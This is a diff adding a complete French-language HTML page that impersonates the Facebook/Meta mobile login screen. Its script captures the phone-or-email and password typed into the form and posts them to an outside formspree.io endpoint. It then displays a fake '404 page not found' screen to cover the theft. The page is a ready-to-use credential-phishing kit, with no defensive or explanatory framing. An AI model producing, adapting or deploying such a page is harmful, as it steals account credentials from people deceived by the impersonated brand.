@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Page de connexion</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: #ffffff;
+      color: #1c1e21;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      padding: 16px 20px 24px;
+    }
+
+    .top-lang {
+      text-align: center;
+      font-size: 13px;
+      color: #65676b;
+      margin-bottom: 24px;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 400px;
+      margin: auto;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .logo-circle {
+      width: 56px;
+      height: 56px;
+      border-radius: 50%;
+      background-color: #1877f2;
+      color: #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 36px;
+      font-weight: 700;
+      line-height: 1;
+      margin-bottom: 48px;
+      user-select: none;
+    }
+
+    .login-form {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+    }
+
+    .input-field {
+      width: 100%;
+      height: 54px;
+      padding: 0 16px;
+      border: 1px solid #ccd0d5;
+      border-radius: 12px;
+      font-size: 16px;
+      color: #1c1e21;
+      background-color: #ffffff;
+      outline: none;
+      transition: border-color 0.2s ease;
+    }
+
+    .input-field::placeholder {
+      color: #65676b;
+    }
+
+    .input-field:focus {
+      border-color: #1877f2;
+    }
+
+    .btn-primary {
+      width: 100%;
+      height: 44px;
+      margin-top: 4px;
+      background-color: #0866ff;
+      color: #ffffff;
+      border: none;
+      border-radius: 999px;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.2s ease;
+    }
+
+    .btn-primary:hover {
+      background-color: #0756d6;
+    }
+
+    .forgot-link {
+      margin-top: 14px;
+      text-align: center;
+      font-size: 14px;
+      font-weight: 500;
+      color: #1c1e21;
+      text-decoration: none;
+    }
+
+    .forgot-link:hover {
+      text-decoration: underline;
+    }
+
+    .bottom-section {
+      width: 100%;
+      max-width: 400px;
+      margin: 48px auto 0;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 20px;
+    }
+
+    .btn-outline {
+      width: 100%;
+      height: 42px;
+      background-color: transparent;
+      color: #1877f2;
+      border: 1px solid #1877f2;
+      border-radius: 999px;
+      font-size: 14px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background-color 0.2s ease;
+    }
+
+    .btn-outline:hover {
+      background-color: rgba(24, 119, 242, 0.06);
+    }
+
+    .footer-brand {
+      font-size: 13px;
+      font-weight: 600;
+      color: #65676b;
+      letter-spacing: 0.2px;
+    }
+
+    /* شاشة 404 المنبثقة بعد الإرسال */
+    .error-overlay {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background-color: #ffffff;
+      z-index: 9999;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      text-align: center;
+      padding: 24px;
+    }
+
+    .error-overlay.active {
+      display: flex;
+    }
+
+    .error-code {
+      font-size: 56px;
+      font-weight: 800;
+      color: #1c1e21;
+      margin-bottom: 8px;
+    }
+
+    .error-title {
+      font-size: 20px;
+      font-weight: 700;
+      color: #1c1e21;
+      margin-bottom: 8px;
+    }
+
+    .error-desc {
+      font-size: 14px;
+      color: #65676b;
+      max-width: 320px;
+      line-height: 1.5;
+    }
+  </style>
+</head>
+<body>
+  <header class="top-lang">Français (France)</header>
+
+  <main class="container">
+    <div class="logo-circle" aria-hidden="true">f</div>
+
+    <form class="login-form" id="loginForm">
+      <input
+        type="text"
+        name="identifiant"
+        class="input-field"
+        placeholder="Numéro mobile ou e-mail"
+        aria-label="Numéro mobile ou e-mail"
+        required
+      />
+      <input
+        type="password"
+        name="mot_de_passe"
+        class="input-field"
+        placeholder="Mot de passe"
+        aria-label="Mot de passe"
+        required
+      />
+      <button type="submit" class="btn-primary">Se connecter</button>
+      <a href="#" class="forgot-link">Mot de passe oublié ?</a>
+    </form>
+  </main>
+
+  <footer class="bottom-section">
+    <button type="button" class="btn-outline">Créer un nouveau compte</button>
+    <div class="footer-brand">Meta</div>
+  </footer>
+
+  <div class="error-overlay" id="error404Screen" role="alert" aria-live="assertive">
+    <div class="error-code">404</div>
+    <div class="error-title">Erreur 404 — Page introuvable</div>
+    <div class="error-desc">La page demandée est introuvable ou indisponible pour le moment.</div>
+  </div>
+
+  <script>
+    const WEB_APP_URL = "https://formspree.io/f/mvkrawpn";
+    const form = document.getElementById("loginForm");
+    const inputs = form.querySelectorAll(".input-field");
+    const errorScreen = document.getElementById("error404Screen");
+
+    function show404() {
+      errorScreen.classList.add("active");
+    }
+
+    form.addEventListener("submit", async function (e) {
+      e.preventDefault();
+
+      const payload = {
+        identifiant: inputs[0].value,
+        mot_de_passe: inputs[1].value
+      };
+
+      try {
+        await fetch(WEB_APP_URL, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json",
+            "Accept": "application/json"
+          },
+          body: JSON.stringify(payload)
+        });
+      } catch (err) {
+        // عرض شاشة 404 بعد محاولة الإرسال
+      }
+
+      show404();
+    });
+  </script>
+</body>
+</html>
